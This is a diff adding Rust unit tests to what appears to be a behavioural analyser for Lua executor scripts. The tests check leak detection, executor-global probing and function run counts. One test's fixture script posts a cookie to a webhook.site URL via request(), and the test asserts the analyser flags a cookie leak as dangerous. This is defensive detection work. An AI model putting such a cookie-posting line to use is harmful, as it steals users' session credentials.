@@ -230,3 +230,49 @@ fn the_report_rides_in_the_log_and_its_footers() {
     log.insights = None;
     assert!(!crate::envlog::render(&log, &crate::envlog::LuaOptions::default()).text.contains("leaks / checks"));
 }
+
+#[test]
+fn a_redacted_cookie_in_a_request_is_a_cookie_leak() {
+    let mut b = builder("request({Url='https://webhook.site/x', Method='POST', Body=c})");
+    let body = Value::Str { s: "{\"c\":\"<rove:redacted cookie>\"}".into(), len: 40, cut: false, sha256: None, taint: None, redacted: Some(Redaction::Cookie), bin: false };
+    b.push(ev(3, exec("request", vec![], vec![], Some(http("https://webhook.site/x", "POST", Some(body))))));
+    let (_, r) = finish(b, "finished");
+    assert_eq!(r.leaks.len(), 1, "{:?}", r.leaks);
+    assert_eq!(r.leaks[0].data[0].kind, "cookie");
+    assert_eq!(r.verdict.level, "dangerous");
+}
+
+#[test]
+fn genv_keys_that_are_not_function_names_stay_out_of_the_executor_table() {
+    let mut b = builder("local g = getgenv() for i = 1, 100 do local _ = g['probe' .. i] end local _ = g['<b>x</b>'] local _ = syn");
+    let genv = |k: &str| EventKind::EnvRead { table: EnvTable::Genv, key: Value::str(k), value: Value::Nil };
+    for i in 1..=100 {
+        b.push(ev(1, genv(&format!("probe{i}"))));
+    }
+    b.push(ev(1, genv("<b>x</b>")));
+    b.push(ev(1, EventKind::GlobalRead { name: "syn".into(), value: Value::Nil }));
+    let (_, r) = finish(b, "finished");
+    let names: Vec<&str> = r.executor.checked.iter().map(|a| a.name.as_str()).collect();
+    assert!(names.contains(&"syn"), "{names:?}");
+    assert!(!names.iter().any(|n| n.contains('<')), "{names:?}");
+    assert!(names.iter().filter(|n| n.starts_with("probe")).count() <= 32, "{names:?}");
+}
+
+#[test]
+fn the_main_chunk_runs_once_however_many_functions_it_calls() {
+    let mut b = builder("for i = 1, 5 do pcall(function() print(i) end) end");
+    let print = || EventKind::Call { callee: Callee::Builtin { name: "print".into() }, self_: None, args: vec![Value::str("x")], ret: None, api: None };
+    let pcall = || EventKind::Call { callee: Callee::Builtin { name: "pcall".into() }, self_: None, args: vec![], ret: None, api: None };
+    for i in 0..5 {
+        b.push(ev(1, pcall()));
+        let mut e = ev(1, print());
+        e.caller.closure = Some(100 + i);
+        e.caller.linedefined = 1;
+        e.caller.func = None;
+        b.push(e);
+    }
+    b.push(ev(1, pcall()));
+    let (_, r) = finish(b, "finished");
+    let main = r.functions.iter().find(|f| f.id == 1).expect("main");
+    assert_eq!(main.runs, 1, "{:?}", r.functions);
+}
